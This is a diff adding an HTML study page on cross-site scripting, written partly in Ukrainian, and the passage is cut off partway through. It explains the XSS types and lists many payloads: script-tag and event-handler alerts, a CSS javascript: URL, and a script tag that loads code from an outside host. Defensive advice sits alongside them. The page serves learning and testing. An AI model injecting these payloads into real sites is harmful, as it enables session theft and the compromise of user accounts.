@@ -1,0 +1,934 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+	<meta charset="UTF-8">
+	<meta name="viewport" content="width=device-width, initial-scale=1.0">
+	<title>CS / T - XSS</title>
+  <link href="../../../man.css" rel="stylesheet" type="text/css">
+	<link href="../../../code_style.css" rel="stylesheet" type="text/css">
+</head>
+
+
+<body class="new_style">
+<div class="new_block_row">
+		<div id="show_info" class="resized">
+			<div class="info"></div>
+		</div>
+
+		<div class="block left_menu">
+				<ul>
+					<li> <a href="#TYPES OF XSS" class="content_2">TYPES OF XSS</a></li><br>
+					<li> <a href="#PAYLOADS" class="content_2">PAYLOADS</a></li><br>
+					<li> <a href="#URL PARAMETERS" class="content_2">URL PARAMETERS</a></li><br>
+					<li> <a href="#TOOLS" class="content_2">TOOLS</a></li><br>
+					<hr>
+					<li> <a href="vectors.html" target="_blank" class="link ping_dark_bold">ATTACK VECTORS</a></li><br>
+					<li> <a href="testing_protocol.html" target="_blank" class="link ping_dark_bold">TESTING PROTOCOL</a></li><br>
+					<li> <a href="../monitoring.html" target="_blank" class="link ping_dark_bold">MONITORING</a></li><br>
+					<li> <a href="learn.html" target="_blank" class="link ping_dark_bold">LEARN</a></li><br>
+				</ul>
+		</div>
+
+		<div class="main_resized_v3">
+				<div class="main_resized_v3">
+						<h3 class="title">CS / T - XSS</h3>
+
+						<h4 id="TYPES OF XSS" class="content_2">TYPES OF XSS</h4>
+						<div class="block">
+								<div class="block_list">
+									<a href="Description" class="content show_popup">Description</a><br class="mar_">
+									<a href="Stored_XSS" class="content show_popup">Stored XSS</a><br class="mar_">
+									<a href="Reflected_XSS" class="content show_popup">Reflected XSS</a><br class="mar_">
+									<a href="DOM_based_XSS" class="content show_popup">DOM-based XSS</a><br class="mar_">
+									<a href="Blind_XSS" class="content show_popup">Blind XSS</a><br class="mar_">
+									<a href="MIME-sniffing_XSS" class="content show_popup">MIME-sniffing XSS</a><br class="mar_">
+									<a href="Non-persistent_XSS" class="content show_popup">Non-persistent XSS</a><br class="mar_">
+									<a href="Filter_Evasion_XSS" class="content show_popup">Filter Evasion XSS</a><br><br>
+									<a href="Protection" class="content show_popup">Protection</a>
+							 </div>
+						</div><br>
+
+
+						<h4 id="PAYLOADS" class="content_2">PAYLOADS</h4>
+						<div class="block">
+								<div class="block_list">
+									<a href="Inline_Script_XSS" class="content show_popup">Inline Script XSS</a><br class="mar_">
+									<a href="Event_Handlers_XSS" class="content show_popup">Event Handlers XSS </a><br class="mar_">
+									<a href="External_Script_XSS" class="content show_popup">External Script XSS</a><br class="mar_">
+									<!-- <a href="#" onclick="alert(1)">Click me</a> -->
+							 </div>
+						</div><br>
+
+
+						<h4 id="URL PARAMETERS" class="content_2">URL PARAMETERS</h4>
+						<div class="block">
+								<div class="block_list">
+									<a href="Manual" class="content show_popup">Manual</a><br class="mar_">
+									<a href="list_url_param.html" target="_blank" class="link ping_dark_bold">List of URL-Parameters</a><br><br>
+
+									<a href="Search" class="content show_popup">Search</a><br class="mar_">
+									<a href="Filters" class="content show_popup">Filters</a><br class="mar_">
+									<a href="ID" class="content show_popup">ID</a><br class="mar_">
+									<a href="Authorization" class="content show_popup">Authorization</a><br class="mar_">
+									<a href="Navigation" class="content show_popup">Navigation</a><br class="mar_">
+									<a href="Comments_and_text" class="content show_popup">Comments and text</a><br class="mar_">
+									<a href="Dates_and_time" class="content show_popup">Dates and time</a><br class="mar_">
+									<a href="Language" class="content show_popup">Language</a><br class="mar_">
+									<a href="JSON" class="content show_popup">JSON</a><br class="mar_">
+							 </div>
+						</div><br>
+
+
+
+						<h4 id="TOOLS_Burp_Suite" class="content_2">TOOLS</h4>
+						<div class="block">
+								<div class="block_list">
+									<p class="pm-0">
+										<a href="Burp_Suite" class="content show_popup">Burp Suite</a>
+										<a href="tools/burp_suite.html" target="_blank"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512" width="10" height="10"> <path d="M320 0c-17.7 0-32 14.3-32 32s14.3 32 32 32l82.7 0L201.4 265.4c-12.5 12.5-12.5 32.8 0 45.3s32.8 12.5 45.3 0L448 109.3l0 82.7c0 17.7 14.3 32 32 32s32-14.3 32-32l0-160c0-17.7-14.3-32-32-32L320 0zM80 32C35.8 32 0 67.8 0 112L0 432c0 44.2 35.8 80 80 80l320 0c44.2 0 80-35.8 80-80l0-112c0-17.7-14.3-32-32-32s-32 14.3-32 32l0 112c0 8.8-7.2 16-16 16L80 448c-8.8 0-16-7.2-16-16l0-320c0-8.8 7.2-16 16-16l112 0c17.7 0 32-14.3 32-32s-14.3-32-32-32L80 32z" fill="#ff0078"/></svg></a>
+										<br class="mar_">
+
+										<a href="XSS_Templates" class="content show_popup">XSS Templates</a> <br class="mar_">
+
+										<a href="Reports" class="content show_popup">Reports</a> <br class="mar_">
+									</p>
+								</div>
+						</div><br>
+
+
+
+
+
+
+
+		        <!-- <h4 id="Nav" class="content_2">Nav</h4>
+		        <div class="block">
+		            <div class="block_list">
+		           </div>
+		        </div> -->
+
+			   </div>
+		</div>
+
+
+</div>
+
+
+
+
+
+
+
+
+
+
+
+
+
+<div> <!-- THEORY XSS . THEORY XSS . THEORY XSS . THEORY XSS . THEORY XSS -->
+	 <div id="Description" class="d-none">
+		 <p class="p-0"><span class="one"><span class="comment">THEORY XSS</span> / Description</span></p><br>
+			 <div class="block_two">
+				 <p class="pm-0">
+					 Is an attack where code is injected into web pages, which is then executed in the browsers of other users.<br><br>
+					 Дані надходять у програму через ненадійне джерело, найчастіше через веб-запит.<br>
+					 Дані включаються в динамічний вміст, який надсилається користувачу без перевірки на шкідливий вміст.<br><br>
+
+					 Шкідливий вміст, який надсилається браузеру, часто має форму сегмента JavaScript, але також може включати HTML, Flash або будь-який інший тип коду, який може виконувати браузер. Різноманітність атак на основі XSS майже безмежна, але зазвичай вони включають передачу зловмиснику особистих даних, як-от файлів cookie або іншої інформації про сеанс, перенаправлення на веб-контент, який контролює зловмисник, або виконання інших зловмисних операцій на комп’ютері користувача. під виглядом вразливого сайту.
+				 </p>
+			 </div>
+
+			 <p class="pm-0"><span class="two_s">Наслідки атаки XSS</span></p>
+			 <div class="block_two">
+				 <p class="pm-0">
+					 Компрометації облікового запису. Найсерйозніші XSS-атаки передбачають розкриття файлу cookie сеансу користувача, що дозволяє зловмиснику захопити сеанс користувача та заволодіти обліковим записом. Інші шкідливі атаки включають розголошення файлів кінцевого користувача, встановлення троянських програм, перенаправлення користувача на іншу сторінку чи сайт або зміну подання вмісту. Уразливість XSS, що дозволяє зловмиснику змінити прес-реліз або новину, може вплинути на курс акцій компанії або знизити довіру споживачів. Уразливість XSS на фармацевтичному сайті може дозволити зловмиснику змінити інформацію про дозування, що призведе до передозування.
+				 </p>
+			 </div>
+	 </div>
+
+	 <div id="Stored_XSS" class="d-none">
+		 <p class="p-0"><span class="one"><span class="comment">THEORY XSS /</span> Stored_XSS</span></p><br>
+			 <div class="block_two">
+				 <p class="pm-0">Is a type of XSS attack where a malicious script is stored on the server and executed in users' browsers when they visit the affected page. </p>
+			 </div>
+			 <p class="pm-0"><span class="two_s">Mechanism</span></p>
+			<div class="block_two">
+				<p class="pm-0">
+					<span class="green_two">Target</span> <br>
+					A vulnerable web application that incorrectly handles incoming data. The web application accepts user input.
+					For example through forms, comments, messages. And stores it on the server without proper validation or sanitization.<br><br>
+
+					<span class="green_two">Injection of Malicious Code</span> <br>
+					The attacker enters the script in a vulnerable input field (for example, in the comment field, feedback or user profile). This code stored on the server along with other data.<br><br>
+
+					<span class="green_two">Display of Data on the Web Page</span><br>
+					<span class="three">User Loads the Page:</span> When other users visit the page that displays the stored input (e.g., reading comments or viewing a profile), the web application sends the stored data from the server to the user's browser.<br class="mar_">
+					<span class="three">Execution of Malicious Code:</span> The user's browser interprets the received data as part of the web page, and the malicious script is executed in the context of that page.
+				</p>
+			</div>
+
+			 <p class="pm-0"><span class="two_s">An example of an attack</span></p>
+			 <div class="block_two formatted">
+				 <p class="pm-0">
+					 <span class="comment">1. The attacker enters malicious code</span><br class="mar_">
+					 &lt;script&gt;<span class="attribute_2">alert</span>(<span class="value">'Your site is hacked!'</span>);&lt;/script&gt; <br><br><br>
+
+					 <span class="comment">2. The code is stored in the database</span> <br class="mar_">
+					 <span class="attribute_3">INSERT INTO</span> comments (text) <span class="attribute_3">VALUES</span> (<span class="value">'&lt;script&gt;alert("Your site is hacked!");&lt;/script&gt;'</span>); <br><br><br>
+
+					 <span class="comment">3. Users open the page <br>When the page displays data from the database, the browser executes this code, for example </span><br class="mar_">
+					 &lt;<span class="tag">div</span> <span class="attribute"> class</span>=<span class="value">"comment"</span>&gt; <br>
+				   &nbsp; &lt;<span class="tag">script</span>&gt;<span class="attribute_2">alert</span>(<span class="value">'Your site is hacked!'</span>);&lt;/script&gt; <br>
+				   &lt;/div&gt;
+				 </p>
+			 </div>
+
+
+			 <p class="pm-0"><span class="two_s">Consequences of Executing Malicious Code</span></p>
+			 <div class="block_two">
+				 <p class="pm-0">
+					 <span class="green_two">Session Hijacking:</span> The attacker can use the executed script to steal session cookies or other confidential user information.<br class="mar_">
+					 <span class="green_two">Page Content Manipulation:</span> The script can alter the appearance of the page, insert fake forms to collect data, or change the behavior of the page. <br class="mar_">
+					 <span class="green_two">Using the Victim's Browser:</span> Automated actions can be performed on behalf of the user, such as sending requests or posting data. <br class="mar_">
+					 <span class="green_two">Potential Attack Chain:</span> If the malicious code has the ability to spread to other user accounts (e.g., through automated comments), the attack can scale and affect more users.
+				 </p>
+			 </div>
+	 </div>
+
+	 <div id="Reflected_XSS" class="d-none">
+		 <p class="p-0"><span class="one"><span class="comment">THEORY XSS</span> / Reflected XSS</span></p><br>
+			 <div class="block_two">
+				 <p class="pm-0">
+					 &nbsp; Reflected атаки доставляються наприклад, у повідомленні електронної пошти або на іншому сайті. Коли користувача обманом змушують натиснути посилання, надіслати спеціально створену форму або навіть просто перейти на сайт, ін’єктований код переходить на вразливий сайт, який відображає атаку назад у браузер користувача. Потім браузер виконує код, оскільки він надійшов із «надійного» сервера. <br>&nbsp; Reflected XSS також іноді називають непостійним або XSS типу I (атака здійснюється через один цикл запиту/відповіді).
+				 </p>
+			 </div>
+			 <p class="pm-0"><span class="two_s">Mechanism</span></p>
+			<div class="block_two">
+				<p>
+					<span class="green_two">Введення шкідливого коду</span> <br>
+					 Це може бути зроблено через: <br>- URL-параметри. <br>- Дані, надіслані через форму. <br>- Заголовки HTTP.
+				</p>
+				<p>
+					<span class="green_two">Недостатня фільтрація на сервері</span> <br>
+					Сервер отримує параметр q і включає його у відповідь без належної обробки (фільтрації або екранування).
+				</p>
+				<p class="pm-0">
+					<span class="green_two">Виконання в браузері</span> <br>
+					- Коли клієнт відкриває посилання, браузер отримує сторінку, що містить вставлений JavaScript. <br>
+					- Браузер виконує цей код, оскільки він вважається частиною легітимного контенту сайту.
+				</p>
+			</div>
+			<p class="pm-0"><span class="two_s">Consequences of Executing Malicious Code</span></p>
+			<div class="block_two">
+				<p class="pm-0">
+					- Отримання cookies або сесію користувача. <br> - Перенаправлення на фішингову сторінку.
+				</p>
+			</div>
+
+			<p class="pm-0"><span class="two_s">An example of an attack</span></p>
+			<div class="block_two formatted">
+				<p class="pm-0">
+					<span class="green_two">Форма пошуку</span><br>
+					<span class="comment">1. Атакер створює шкідливе посилання. Шкідливий код вставляється як частина URL.</span><br class="mar_">
+					https://example.com/page?name=&lt;script&gt;<span class="attribute_2">alert</span>(<span class="value">'XSS'</span>);&lt;/script&gt;
+
+
+				</p>
+			</div>
+	 </div>
+
+	 <div id="DOM_based_XSS" class="d-none">
+		 <p class="p-0"><span class="one"><span class="comment">THEORY XSS</span> / DOM based XSS</span></p><br>
+			 <div class="block_two">
+				 <p class="pm-0">
+					 <a href="https://owasp.org/www-community/attacks/DOM_Based_XSS" class="link" target="_blank">owasp.org</a><br>
+				 </p>
+			 </div>
+	 </div>
+
+	 <div id="Blind_XSS" class="d-none">
+		 <p class="p-0"><span class="one"><span class="comment">THEORY XSS</span> / Blind XSS</span></p><br>
+			 <div class="block_two">
+				 <p class="pm-0">
+					 Сліпий міжсайтовий сценарій є формою постійного XSS. Зазвичай це відбувається, коли корисне навантаження зловмисника зберігається на сервері та повертається жертві з серверної програми. Наприклад, у формах зворотного зв’язку зловмисник може надіслати зловмисне корисне навантаження за допомогою форми, і коли серверний користувач/адміністратор програми відкриє надіслану форму зловмисника через серверну програму, корисне навантаження зловмисника буде виконано. Сліпий міжсайтовий сценарій важко підтвердити в реальному світі, але одним із найкращих інструментів для цього є XSS Hunter.
+				 </p>
+			 </div>
+	 </div>
+
+	 <div id="Protection" class="d-none">
+		 <p class="p-0"><span class="one"><span class="comment">THEORY XSS</span> / Protection</span></p><br>
+			 <div class="block_two">
+				 <p class="pm-0">
+						Важливо вимкнути підтримку HTTP TRACE на всіх веб-серверах. Зловмисник може викрасти дані cookie через Javascript, навіть якщо document.cookie вимкнено або не підтримується клієнтом. Ця атака встановлюється, коли користувач публікує шкідливий сценарій на форумі, тому, коли інший користувач натискає посилання, запускається асинхронний виклик HTTP Trace, який збирає інформацію про файли cookie користувача з сервера, а потім надсилає її на інший шкідливий сервер, який збирає інформацію про файли cookie, щоб зловмисник міг здійснити атаку із захопленням сесії. Це легко пом’якшити, видаливши підтримку HTTP TRACE на всіх веб-серверах. <br><br>
+						- OWASP XSS Prevention Cheat Sheet - <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html" class="link" target="_blank">owasp.org</a><br>
+				 </p>
+			 </div>
+	 </div>
+</div>
+
+
+<div> <!-- PAYLOADS -->
+	<div id="Inline_Script_XSS" class="d-none">
+			<p><span class="one"><span class="comment">PAYLOADS / </span>Inline Script XSS</span></p>
+				<div class="block_two formatted">
+					<p class="pm-0">
+						&lt;script&gt;<span class="attribute">alert</span>(<span class="value">'XSS'</span>)&lt;/script&gt;
+					</p>
+				</div>
+
+				<p class="pm-0"><span class="two_s">How this XSS works</span></p>
+				<div class="block_two formatted">
+					<p class="pm-0">
+						1. Пряма ін'єкція скрипта: Тег &lt;script&gt; безпосередньо вставляється у веб-сторінку. <br class="mar_">
+						2. Виконання функції alert: JavaScript-функція alert() відображає спливаюче вікно. <br class="mar_">
+						3. Автоматичне виконання: Якщо веб-додаток не фільтрує введені дані, скрипт виконається одразу після завантаження сторінки. <br><br>
+						Ця атака демонструє базову XSS-вразливість, яка дозволяє зловмисникам виконувати довільний JavaScript у браузері користувача.
+					</p>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Specification</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						<span class="green_two">Тип XSS:</span> Залежно від контексту може бути DOM-based XSS, Reflected XSS, або Stored XSS.. <br class="mar_">
+						<span class="green_two">Простота атаки:</span> Надзвичайно проста, не потребує обфускації. <br class="mar_">
+						<span class="green_two">Залежність:</span> Спрацьовує лише, якщо додаток не екранує або не фільтрує теги &lt;script&gt; <br class="mar_">
+						<span class="green_two">Тестування вразливостей:</span> Часто використовується як базовий тест для виявлення XSS-уразливостей. Ця атака є базовою формою Stored XSS або Reflected XSS, залежно від того, де і як вставляється шкідливий код. <br class="mar_">
+					</p>
+				</div>
+
+				<p class="pm-0"><span class="two_s">Danger</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						- Виконання JavaScript-коду, що відкриває можливості для шкідливих дій. <br> - Викрадення сесій через доступ до document.cookie. <br> - Крадіжка облікових даних шляхом перехоплення введених у форми даних. <br> - Фішингові атаки через маніпуляцію DOM. <br> - Автоматичні редиректи на шкідливі сайти.
+					</p>
+				</div>
+
+				<p class="pm-0"><span class="two_s">Protection</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						<span class="green_two">Фільтрація введення:</span> Заборона введення спеціальних символів, таких як <, >, " тощо, якщо вони не потрібні. <br class="mar_">
+						<span class="green_two">Ескейпинг вихідних даних:</span> HTML-екранування. <br> JavaScript-екранування для вбудованих скриптів. <br class="mar_">
+						<span class="green_two">Content Security Policy (CSP):</span> Встановити строгий CSP, щоб обмежити виконання скриптів через script-src 'self' або script-src 'nonce-...'.. <br class="mar_">
+						<span class="green_two">HTTPOnly cookies:</span>Запобігає доступу до сесійних cookies через JavaScript. <br class="mar_">
+						<span class="green_two">Строга валідація введених даних:</span> Дозволяти лише безпечні символи та очікувані типи даних. <br class="mar_">
+					</p>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Usage scenarios</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						Ця XSS-вразливість може з'явитися у веб-додатках, які: <br>
+						- Відображають введений користувачем контент без належної санітизації.<br>
+						- Дозволяють пряме введення HTML або скриптів у коментарях чи профілях користувачів. <br>
+						- Не використовують заходи безпеки, такі як CSP та валідація введених даних.
+					</p>
+				</div>
+	</div>
+
+
+	<div id="Event_Handlers_XSS" class="d-none">
+			<p><span class="one"><span class="comment">PAYLOADS / </span>Event Handlers XSS</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						Обробники подій можуть бути застосовані до багатьох елементів і використовуються для виконання JavaScript-коду під час взаємодії користувача зі сторінкою. <br class="mar_">
+						<span class="green_two">Тип XSS:</span> Reflected XSS, Stored XSS та DOM-based XSS.  <br class="mar_">
+						<span class="green_two">Простота атаки:</span> Легко реалізуються, якщо введені дані не фільтруються.
+					</p>
+				</div>
+
+				<p class="pm-0"><span class="two_s">Mouse Events</span></p>
+				<div class="block_two">
+					<p>- Активуються при наведенні, натисканні або русі миші.</p>
+					<table class="table_exactly">
+						<tbody>
+							<tr><td><span class="green_two">onclick</span></td><td>&lt;button onclick="alert('XSS')"&gt;Click&lt;/button> </td></tr>
+							<tr><td><span class="green_two">ondblclick</span></td><td>&lt;div ondblclick="alert('XSS')"&gt;Double Click&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onmousedown</span></td><td>&lt;div onmousedown="alert('XSS')"&gt;Mouse Down&lt;/div&gt;</td></tr>
+							<tr><td><span class="green_two">onmouseup</span></td><td>&lt;div onmouseup="alert('XSS')"&gt;Mouse Up&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onmouseover</span></td><td>&lt;div onmouseover="alert('XSS')"&gt;Hover Me&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onmousemove</span></td><td>&lt;div onmousemove="alert('XSS')"&lt;Move Mouse&gt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onmouseout</span></td><td>&lt;div onmouseout="alert('XSS')"&gt;Mouse Out&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onmouseenter</span></td><td>&lt;div onmouseenter="alert('XSS')"&gt;Enter&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onmouseleave</span></td><td>&lt;div onmouseleave="alert('XSS')"&gt;Leave&lt;/div&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+
+				<p class="pm-0"><span class="two_s">Keyboard Events</span></p>
+				<div class="block_two">
+					<p> - Активуються при натисканні клавіш. <br> - Можуть бути використані для кейлоггінгу <br> - Вхідні поля можуть використовуватися для викрадення даних. </p>
+					<table class="table_exactly">
+						<tbody>
+							<tr><td><span class="green_two">onkeydown</span></td><td>&lt;input onkeydown="alert('XSS')"&gt; </td></tr>
+							<tr><td><span class="green_two">onkeypress</span></td><td>&lt;input onkeypress="alert('XSS')"&gt; </td></tr>
+							<tr><td><span class="green_two">onkeyup</span></td><td>&lt;input onkeyup="alert('XSS')"&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+
+				<p class="pm-0"><span class="two_s">Focus Events</span></p>
+				<div class="block_two">
+					<p>- Активуються коли користувач активує або залишає елемент. <br> - Може викликати XSS, коли користувач натискає або переходить між полями форми. </p>
+					<table class="table_exactly">
+						<tbody>
+							<tr><td><span class="green_two">onfocus</span></td><td>&lt;input onfocus="alert('XSS')"&gt; </td></tr>
+							<tr><td><span class="green_two">onblur</span></td><td>&lt;input onblur="alert('XSS')"&gt; </td></tr>
+							<tr><td><span class="green_two">onfocusin</span></td><td>&lt;div onfocusin="alert('XSS')"&gt;Focus In&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onfocusout</span></td><td>&lt;div onfocusout="alert('XSS')"&gt;Focus Out&lt;/div&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Focus Events</span></p>
+				<div class="block_two">
+					<p>- Активуються коли браузер завантажує або не може завантажити ресурс. <br> -  onerror може спрацьовувати навіть без взаємодії користувача. <br> - onload запускається автоматично при завантаженні сторінки або зображення. </p>
+					<table class="table_exactly">
+						<tbody>
+							<tr><td><span class="green_two">onload</span></td><td>&lt;body onload="alert('XSS')"&gt; </td></tr>
+							<tr><td><span class="green_two">onerror</span></td><td>&lt;img src=x onerror="alert('XSS')"&gt; </td></tr>
+							<tr><td><span class="green_two">onabort</span></td><td>&lt;img src=x onabort="alert('XSS')"&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Focus Events</span></p>
+				<div class="block_two">
+					<p>- Використовуються для атаки XSS через форми та введені дані. <br> - onsubmit може використовуватися для перехоплення форми та відправки даних на сторонній сервер. <br> - onchange і oninput можуть використовуватися для миттєвого збору введених даних. </p>
+					<table class="table_exactly">
+						<tbody>
+							<tr><td><span class="green_two">onsubmit</span></td><td>&lt;form onsubmit="alert('XSS')"&gt;&lt;input type="submit"&gt;&lt;/form&gt; </td></tr>
+							<tr><td><span class="green_two">onreset</span></td><td>&lt;form onreset="alert('XSS')"&gt;&lt;input type="reset"&gt; &lt;/form&gt; </td></tr>
+							<tr><td><span class="green_two">onchange</span></td><td>&lt;input type="text" onchange="alert('XSS')"&gt; </td></tr>
+							<tr><td><span class="green_two">oninput</span></td><td>&lt;input type="text" oninput="alert('XSS')"&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+
+				<p class="pm-0"><span class="two_s">Focus Events</span></p>
+				<div class="block_two">
+					<p>- Використовуються для перехоплення копійованих або вставлених даних. <br> - Можна змінити вставлений контент (onpaste). <br> - Атакер може викрасти скопійовану інформацію (oncopy). </p>
+					<table class="table_exactly">
+						<tbody>
+							<tr><td><span class="green_two">oncopy</span></td><td>&lt;div oncopy="alert('XSS')"&gt;Copy this&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">oncut</span></td><td>&lt;div oncut="alert('XSS')"&gt;Cut this&lt;/div&gt; </td></tr>
+							<tr><td><span class="green_two">onpaste</span></td><td>&lt;input onpaste="alert('XSS')"&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+				<p class="pm-0"><span class="two_s">CSS Injection + JavaScript</span></p>
+				<div class="block_two">
+					<table class="table_exactly">
+						<tbody>
+							<tr><td>&lt;div style="background:url(javascript:alert('XSS'))"&gt;Test&lt;/div&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Video, Audio</span></p>
+				<div class="block_two">
+					<table class="table_exactly">
+						<tbody>
+							<tr><td>&lt;video src=x onerror="alert('XSS')"&gt;&lt;/video&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+
+				<p class="pm-0"><span class="two_s">setTimeout and setInterval</span></p>
+				<div class="block_two">
+					<table class="table_exactly">
+						<tbody>
+							<tr><td>&lt;div onmouseover="setTimeout('alert(\'XSS\')', 1000)"&gt;Hover me&lt;/div&gt; </td></tr>
+						</tbody>
+					</table>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Protection</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						- Фільтрація небезпечних атрибутів (onclick, onmouseover, onerror тощо). <br class="mar_">
+						- Видалення script та інших активних тегів.<br class="mar_">
+						- Content Security Policy (CSP):<br class="mar_">
+						- Безпечне оновлення DOM (innerText замість innerHTML).<br class="mar_">
+						- Використання бібліотек для санітизації (DOMPurify).
+					</p>
+				</div>
+
+
+
+	</div>
+
+
+	<div id="External_Script_XSS" class="d-none">
+			<p><span class="one"><span class="comment">PAYLOADS / </span>External Script XSS</span></p>
+				<div class="block_two formatted">
+					<p class="pm-0">
+						&lt;<span class="tag">script</span><span class="attribute"> src</span>=<span class="value">"https://test.com"</span><span class="punctuation">&gt;</span><span class="tag">&lt;/script</span>&gt;
+					</p>
+				</div>
+
+				<p class="pm-0"><span class="two_s">How this XSS works</span></p>
+				<div class="block_two formatted">
+					<p class="pm-0">
+						1. тег script: вставляє зовнішній JavaScript файл у веб-сторінку. <br class="mar_">
+						2. src атрибут: Він посилається на URL, де знаходиться JavaScript файл. <br class="mar_">
+						3. Завантаження коду: Браузер завантажує і виконує код з вказаного URL. <br><br>
+						У цьому випадку URL (https://cdn.jsdelivr.net/gh/Moksh45/host-xss.rocks/index.js) може містити шкідливий JavaScript код. Якщо веб-додаток не має належної фільтрації або перевірки введення, цей код буде виконано на стороні клієнта.
+					</p>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Specification</span></p>
+				<div class="block_two">
+					<span class="green_two">Тип XSS:</span> Залежно від контексту може бути DOM-based XSS, Reflected XSS, або Stored XSS.. <br class="mar_">
+					<p class="pm-0"><span class="green_two">Простота атаки:</span> Ця базова XSS атака не використовує методи обходу фільтрації (наприклад, шифрування або обфускацію). Вона залежить від того, що додаток дозволяє вставити теги &lt;script&gt;</p>
+				</div>
+
+				<p class="pm-0"><span class="two_s">Danger</span></p>
+				<div class="block_two">
+					<p class="pm-0">- Викрадання cookies користувача. <br> - Перехоплення сеансів (session hijacking). <br> - Виконання довільного коду в браузері жертви. <br> - Редиректи на фішингові сторінки.</p>
+				</div>
+
+				<p class="pm-0"><span class="two_s">Protection</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						<span class="green_two">Фільтрація введення:</span> Заборона введення спеціальних символів, таких як <, >, " тощо, якщо вони не потрібні. <br class="mar_">
+						<span class="green_two">Ескейпинг вихідних даних:</span> Використання контекстуального ескейпінгу (наприклад, HTML-ескейпинг для вмісту сторінок, JavaScript-ескейпинг для скриптів). <br class="mar_">
+						<span class="green_two">Content Security Policy (CSP):</span> Встановити строгий CSP, щоб обмежити виконання скриптів лише з надійних джерел. <br class="mar_">
+						<span class="green_two">HTTPOnly cookies:</span> Використовувати цей прапорець для запобігання доступу до cookies через JavaScript. <br class="mar_">
+						<span class="green_two">Валідація сторонніх бібліотек:</span> Уникати завантаження JavaScript з неперевірених або ненадійних джерел. <br class="mar_">
+					</p>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">Usage scenarios</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						Такий базовий XSS зустрічається в веб-додатках, які: <br>
+						- Дозволяють користувачам вводити HTML без валідації.<br>
+						- Не застосовують механізми захисту від XSS, як-от CSP або бібліотеки санітизації.
+					</p>
+				</div>
+
+
+				<p class="pm-0"><span class="two_s">link</span></p>
+				<div class="block_two">
+					<p class="pm-0">
+						<a href="https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html#basic-xss-test-without-filter-evasion" class="link" target="_blank">cheatsheetseries.owasp.org</a><br>
+					</p>
+				</div>
+	</div>
+</div>
+
+
+
+<div> <!-- URL PARAMETERS -->
+		<div id="Search" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / Search</span></p>
+				  <p class="pm-0"><span class="two_s">q, s, search, query</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для пошуку, часто відображаються на сторінці без фільтрації.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							https://example.com/search?q=test <br> https://example.com/?search=test <br> https://example.com/?query=test
+						</p>
+					</div>
+		</div>
+
+
+		<div id="Filters" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / Filters</span></p>
+					<p class="pm-0"><span class="two_s">filter, category, type, sort, order</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються у фільтрації та сортуванні товарів або контенту.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							https://example.com/products?category=electronics <br> https://example.com/posts?sort=desc <br> https://example.com/items?order=asc
+						</p>
+					</div>
+		</div>
+
+
+		<div id="ID" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / ID</span></p>
+					<p class="pm-0"><span class="two_s">id, pid, uid, product_id, user, item</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для відображення конкретного товару або профілю користувача.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							https://example.com/product?id=123 <br> https://example.com/user?uid=999 <br> https://example.com/post?pid=456
+						</p>
+					</div>
+		</div>
+
+
+		<div id="Authorization" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / Authorization</span></p>
+					<p class="pm-0"><span class="two_s">token, auth, session, key</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для автентифікації або авторизації.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
+						<p class="pm-0">
+							https://example.com/reset-password?token=abcdef123 <br> https://example.com/login?session=xyz123 <br> https://example.com/auth?key=securekey
+						</p>
+					</div>
+		</div>
+
+
+		<div id="Navigation" class="d-none">
+				<p><span class="one"><span class="comment">URL PARAMETERS</span> / Navigation</span></p>
+					<p class="pm-0"><span class="two_s">page, next, redirect, goto, url, return</span></p>
+					<div class="block_two">
+						<p class="pm-0">Використовуються для пагінації або редиректів.</p>
+					</div>
+					<p class="pm-0"><span class="two_s">Examples URL</span></p>
+					<div class="block_two">
